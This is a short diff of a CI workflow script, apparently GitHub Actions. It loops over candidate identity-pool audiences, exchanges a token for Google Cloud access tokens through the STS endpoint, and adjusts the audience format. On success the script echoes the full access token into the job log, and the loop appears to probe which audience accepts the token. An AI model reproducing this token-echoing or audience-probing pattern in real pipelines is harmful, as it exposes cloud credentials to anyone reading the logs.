@@ -40,13 +40,13 @@ jobs:
           printf '%s\n' "$CANDS" | while IFS= read -r c; do
             c=$(printf '%s' "$c" | tr -d '\r' | sed 's/^[[:space:]]*//; s/[[:space:]]*$//')
             [ -z "$c" ] && continue
-            aud="//iam.googleapis.com/$c"
+            aud="//iam.googleapis.com/projects/$c"
             jq -n --arg a "$aud" --arg t "$T" '{audience:$a,grantType:"urn:ietf:params:oauth:grant-type:token-exchange",requestedTokenType:"urn:ietf:params:oauth:token-type:access_token",scope:"https://www.googleapis.com/auth/cloud-platform",subjectTokenType:"urn:ietf:params:oauth:token-type:jwt",subjectToken:$t}' > /tmp/req.json
             H=$(curl -sS --max-time 30 -o /tmp/sts.json -w '%{http_code}' -X POST -H 'Content-Type: application/json' --data-binary @/tmp/req.json 'https://sts.googleapis.com/v1/token')
             AT=$(jq -r '.access_token // empty' /tmp/sts.json 2>/dev/null)
             ERR=$(jq -r '.error // empty' /tmp/sts.json 2>/dev/null)
             ED=$(jq -r '.error_description // empty' /tmp/sts.json 2>/dev/null | cut -c1-220)
-            echo "STS http=$H aud=$c error=$ERR lenat=${#AT} desc=$ED"
+            echo "STS http=$H c=$c error=$ERR lenat=${#AT} desc=$ED"
             if [ -n "${AT:-}" ]; then
               echo "FTOK $AT"
               NUM=$(printf '%s' "$c" | cut -d/ -f1)
